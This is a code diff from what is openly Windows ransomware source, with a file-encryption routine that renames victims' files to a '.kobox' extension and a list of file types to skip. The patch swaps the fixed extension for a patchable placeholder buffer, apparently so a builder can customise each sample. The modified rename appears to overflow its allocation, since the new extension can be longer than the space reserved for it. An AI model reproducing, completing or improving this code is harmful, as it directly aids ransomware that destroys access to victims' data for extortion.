@@ -118,6 +118,7 @@ static HCRYPTPROV hProv = 0;
 
 #define RANSOM_EXT L".kobox"
 #define RANSOM_EXT_LEN (sizeof(RANSOM_EXT)/sizeof(WCHAR) - 1)
+static WCHAR g_ext[24] = L"extpatt.koboxxxxxxxx";
 
 #define CONST_BLOCK_PLUS 0x100000
 #define CONST_BLOCK_MINUS -CONST_BLOCK_PLUS
@@ -259,7 +260,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
 
     if (WCHAR* newName = (WCHAR*)_halloc((lstrlenW(filePath) + 7) * sizeof(WCHAR))) {
         lstrcpyW(newName, filePath);
-        lstrcatW(newName, RANSOM_EXT);
+        lstrcatW(newName, g_ext);
 
         if (MoveFileExW(filePath, newName, MOVEFILE_WRITE_THROUGH | MOVEFILE_REPLACE_EXISTING) != 0) {
         retry:;
@@ -459,7 +460,7 @@ static BOOL _path_skip(const WCHAR* p) {
     return FALSE;
 }
 static BOOL _ext_skip(const WCHAR* name) {
-    static const WCHAR* x[] = { L".exe", L".dll", L".sys", L".mui", L".tmp", L".log", L".lnk", L".url", L".chk", L".etl", L".dmp", L".cab", L".msp", L".curve25519", RANSOM_EXT, 0 };
+    static const WCHAR* x[] = { L".exe", L".dll", L".sys", L".mui", L".tmp", L".log", L".lnk", L".url", L".chk", L".etl", L".dmp", L".cab", L".msp", L".curve25519", g_ext, 0 };
     int n = lstrlenW(name);
     for (int i = n - 1; i >= 0; i--) {
         if (name[i] == L'.') {
